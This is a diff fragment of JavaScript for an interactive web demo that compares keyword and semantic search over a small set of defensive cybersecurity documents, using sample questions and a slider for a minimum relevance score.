+        {"q": "how do I notice PsExec used on a normal workstation?", "d": "Lateral Movement Detection", "v": 0.445, "first": true},
+        {"q": "signs of pass-the-hash", "d": "Lateral Movement Detection", "v": 0.278, "first": true},
+        {"q": "how do I check whether an email is fake?", "d": "Phishing Email Analysis", "v": 0.395, "first": true},
+        {"q": "what do SPF and DKIM tell me about a sender?", "d": "Phishing Email Analysis", "v": 0.501, "first": true},
+        {"q": "how do attackers use LinkedIn against our staff?", "d": "Phishing Email Analysis", "v": 0.494, "first": true},
+        {"q": "where should internet-facing servers go?", "d": "Network Segmentation for Defence", "v": 0.31, "first": true},
+        {"q": "how do I separate factory systems from the office network?", "d": "Network Segmentation for Defence", "v": 0.316, "first": true},
+        {"q": "what does zero trust mean for our network design?", "d": "Network Segmentation for Defence", "v": 0.386, "first": true}
+    ];
+    const OFF = [
+        {"q": "best pizza restaurants nearby", "d": "Network Segmentation for Defence", "v": 0.114},
+        {"q": "how do I book a meeting room?", "d": "Ransomware Incident Response Playbook", "v": 0.106},
+        {"q": "what is the weather in Madrid tomorrow?", "d": "Ransomware Incident Response Playbook", "v": 0.084},
+        {"q": "how many holidays do I have left?", "d": "Ransomware Incident Response Playbook", "v": 0.077},
+        {"q": "who won the football match last night?", "d": "Mimikatz Credential Theft", "v": 0.076},
+        {"q": "how do I change the toner in the printer?", "d": "Ransomware Incident Response Playbook", "v": 0.123},
+        {"q": "recipe for tomato soup", "d": "Ransomware Incident Response Playbook", "v": 0.064},
+        {"q": "when is the next train to the airport?", "d": "Lateral Movement Detection", "v": 0.129}
+    ];
+    const unpack = function (p) {
+        const raw = Int8Array.from(atob(p), c => c.charCodeAt(0)), len = Math.hypot(...raw);
+        return Array.from(raw, x => x / len);
+    };
+    DOCS.forEach(d => { d.vecs = [unpack(d.t), unpack(d.tt)]; });
+    QUERIES.forEach(q => { q.vec = unpack(q.p); });
+    const dot = (a, b) => a.reduce((s, x, i) => s + x * b[i], 0);
+    const el = id => document.getElementById(id);
+    const FILLER = new Set('how to what should i do when our now a the in is'.split(' '));
+    let current = 0, field = 0;
+
+    QUERIES.forEach(function (q, i) {
+        const b = document.createElement('button');
+        b.type = 'button'; b.textContent = q.q; b.setAttribute('aria-pressed', i === 0);
+        b.onclick = function () { current = i; press('queries', i); search(); };
+        el('queries').append(b);
+    });
+    [...el('fields').children].forEach((b, i) => { b.onclick = function () { field = i; press('fields', i); search(); }; });
+    function press(id, n) { [...el(id).children].forEach((b, i) => b.setAttribute('aria-pressed', i === n)); }
+
+    function search() {
+        const q = QUERIES[current];
+        const words = q.q.toLowerCase().replace(/[?,]/g, '').split(' ').filter(w => !FILLER.has(w));
+        const hits = DOCS.filter(d => words.every(w => ((field ? d.title + ' ' : '') + d.text).toLowerCase().includes(w)));
+        const ranked = DOCS.map(d => ({ d: d, v: dot(q.vec, d.vecs[field]) })).sort((x, y) => y.v - x.v);
+        el('words').textContent = 'Must contain: ' + words.join(', ');
+        el('hits').innerHTML = hits.length
+            ? hits.map(d => '<div class="hf-hit"><span class="lk-chip' + (d.id === q.want ? ' is-good' : '') + '">Match</span>' + d.title + '</div>').join('')
+            : '<div class="hf-none"><b>0 of 6</b>No document contains every word.</div>';
+        el('ranking').innerHTML = ranked.map((r, i) =>
+            '<div class="lk-bar' + (r.d.id === q.want ? ' is-good' : '') + '"><span>' + (i + 1) + '. ' + r.d.title + '</span><i style="--v:' +
+            Math.max(0, r.v * 100).toFixed(1) + '%"></i><output>' + r.v.toFixed(2) + '</output></div>').join('');
+
+        const place = ranked.findIndex(r => r.d.id === q.want) + 1, key = hits.some(d => d.id === q.want);
+        let tone = 'is-good', head, text;
+        if (!q.want) { tone = 'is-warn'; head = 'No document fits, but one still comes first'; text = 'Semantic search ranks what it has. Only a minimum score lets it say "nothing found".'; }
+        else if (key && place > 1) { head = 'Keyword search wins'; text = 'The exact string is there. The model hardly knows this name and puts the right document in place ' + place + '.'; }
+        else if (key) { head = 'Both find the right document'; text = 'Keyword search needs the exact string. Semantic search puts the document first with ' + ranked[0].v.toFixed(2) + '.'; }
+        else if (place === 1) { head = 'Semantic search wins'; text = 'No document has all the words, but the meaning fits. The runner-up is ' + (ranked[0].v - ranked[1].v < 0.03 ? 'very close behind.' : 'clearly behind.'); }
+        else { tone = 'is-bad'; head = 'Both miss the right document'; text = 'It is in place ' + place + ' of 6. ' + (field ? 'The title helps, but not enough.' : 'Its text never uses the words you asked with. See what happens when the title is searched too.'); }
+        el('verdict').className = 'lk-result ' + tone;
+        el('verdict').innerHTML = '<div><b>' + head + '</b><p>' + text + '</p></div>';
+    }
+
+    /* the minimum score: measured scores of 26 questions */
+    const MAX = 0.7;
+    for (let i = 0; i <= 7; i++) {
+        const s = document.createElement('span');
+        s.textContent = i ? '0.' + i : '0'; s.style.setProperty('--v', i / 7 * 100); el('axis').append(s);
+    }
+    function lane(box, list) {
+        const dots = list.map(function (x) {
+            const b = document.createElement('button');
+            b.type = 'button'; b.style.setProperty('--v', x.v / MAX * 100);
+            b.setAttribute('aria-label', x.q + ' ' + x.v.toFixed(2));
+            b.onclick = function () {
+                document.querySelectorAll('.hf-plot button').forEach(y => y.setAttribute('aria-pressed', y === b));
+                el('dotText').innerHTML = '<b>' + x.q + '</b> ' + x.d + ', ' + x.v.toFixed(2) + (x.first === false ? '. Another document ranked higher.' : '');
+            };
+            box.append(b); return { b: b, v: x.v, counts: x.first !== false };
+        }).sort((a, b) => a.v - b.v);
+        return dots;
+    }
+    const lanes = [[el('laneOn'), lane(el('laneOn'), ON)], [el('laneOff'), lane(el('laneOff'), OFF)]];
+    function settle() {                       /* dots that would touch move up or down */
+        lanes.forEach(function (l) {
+            const w = l[0].clientWidth, size = l[1][0].b.offsetWidth + 2, room = l[0].clientHeight / 2 - size / 2, put = [];
+            l[1].forEach(function (d) {
+                const x = d.v / MAX * w;
+                const y = [0, -size, size, -size * 2, size * 2].find(t => Math.abs(t) <= room && put.every(p => Math.hypot(p.x - x, p.y - t) >= size)) || 0;
+                put.push({ x: x, y: y }); d.b.style.setProperty('--h', y);
+            });
+        });
+    }
+    function limit() {
+        const m = +el('min').value;
+        el('minOut').textContent = m.toFixed(2);
+        const n = lanes.map(function (l) {
+            l[0].style.setProperty('--v', m / MAX * 100);
+            return l[1].filter(function (d) { d.b.classList.toggle('is-pass', d.v >= m); return d.counts && d.v >= m; }).length;
+        });
+        el('kept').querySelector('b').textContent = n[0];
+        el('passed').querySelector('b').textContent = n[1];
+        el('kept').className = 'lk-stat' + (n[0] >= 16 ? ' is-good' : n[0] < 12 ? ' is-bad' : '');
+        el('passed').className = 'lk-stat' + (n[1] ? ' is-bad' : ' is-good');
+    }
+    el('min').addEventListener('input', limit);
+    search(); settle(); limit();
+    new ResizeObserver(settle).observe(el('laneOn'));
+})();
+</script>
 {% endblock %}
